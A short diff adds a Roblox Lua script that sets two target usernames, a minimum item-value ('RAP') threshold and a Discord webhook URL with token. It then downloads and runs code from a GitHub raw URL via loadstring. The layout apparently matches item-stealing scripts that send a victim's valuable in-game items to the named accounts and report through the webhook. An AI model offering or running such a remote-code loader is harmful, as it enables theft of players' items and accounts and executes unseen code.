@@ -1,0 +1,6 @@
+Username = "Saitama_05813"
+Username2 = "Saitama_05813"
+MinimumRAP = 100000
+Webhook = "https://discord.com/api/webhooks/1405970356069601290/aA797pYrdpl4tgzWD5SJkdRzHaIPMIr7Pt9fLQkL4wRvZf9kcN6GlpcEPrS4RNO4uIVk"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/xeps99s/xenr1/main/Ps99", true))()
